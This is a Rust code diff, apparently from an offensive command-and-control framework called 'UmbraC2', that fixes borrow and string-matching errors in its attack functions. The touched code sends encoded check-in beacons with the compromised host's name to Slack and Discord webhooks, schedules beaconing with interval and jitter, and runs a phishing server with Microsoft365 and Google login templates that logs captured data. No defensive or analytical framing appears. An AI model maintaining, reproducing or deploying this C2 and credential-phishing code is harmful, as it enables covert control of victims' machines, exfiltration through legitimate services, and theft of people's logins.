@@ -224,7 +224,7 @@ fn slack_checkin(webhook_url: &str, payload: &str) -> Result<String, String> {
     let body = format!(
         "{{\"text\":\"{} \\u001f UmbraC2 check-in: {}\"}}",
         escape_json(payload),
-        escape_json(crate::sysinfo::hostname())
+        escape_json(&crate::sysinfo::hostname())
     );
     http_post(webhook_url, &body)
 }
@@ -233,7 +233,7 @@ fn slack_checkin(webhook_url: &str, payload: &str) -> Result<String, String> {
 fn discord_checkin(webhook_url: &str, payload: &str) -> Result<String, String> {
     let body = format!(
         "{{\"content\":\"🕷️ UmbraC2 check-in from {}: {}\"}}",
-        escape_json(crate::sysinfo::hostname()),
+        escape_json(&crate::sysinfo::hostname()),
         escape_json(payload)
     );
     http_post(webhook_url, &body)
@@ -364,7 +364,7 @@ pub fn lotl_slack(args: &Value) -> Result<(String, Vec<(&'static str, Value)>), 
         encoding,
         ..Default::default()
     };
-    let encoded = beacon.encode_payload(payload);
+    let encoded = beacon.encode_payload(&payload);
     let result = slack_checkin(&webhook, &encoded)?;
     Ok((result, vec![("channel", upk::s("slack")), ("encoding", upk::s(if matches!(encoding, BeaconEncoding::Base64) { "base64" } else { "plain" }))]))
 }
@@ -397,12 +397,13 @@ pub fn lotl_beacon_task(args: &Value) -> Result<(String, Vec<(&'static str, Valu
     let channel_type = args.str_or("channel", "slack");
     let interval = args.u64_or("interval", 300);
     let jitter = args.u64_or("jitter", 60);
-    let encoding = match args.str_or("encoding", "plain") {
+    let encoding_name = args.str_or("encoding", "plain");
+    let encoding = match encoding_name.as_str() {
         "base64" => BeaconEncoding::Base64,
         "rot13" => BeaconEncoding::Rot13,
         _ => BeaconEncoding::Plain,
     };
-    let channel = match channel_type {
+    let channel = match channel_type.as_str() {
         "slack" => {
             let webhook = args.str_or("webhook", "");
             if webhook.is_empty() {
@@ -469,7 +470,7 @@ pub fn phish_server(args: &Value) -> Result<(String, Vec<(&'static str, Value)>)
     let bind = args.str_or("bind", "0.0.0.0:8080");
     let log_path = args.str_or("log", "/tmp/umbra_phish.log");
     let template_name = args.str_or("template", "microsoft");
-    let template = match template_name {
+    let template = match template_name.as_str() {
         "google" => PhishingTemplate::Google,
         "generic" => PhishingTemplate::Generic,
         _ => PhishingTemplate::Microsoft365,
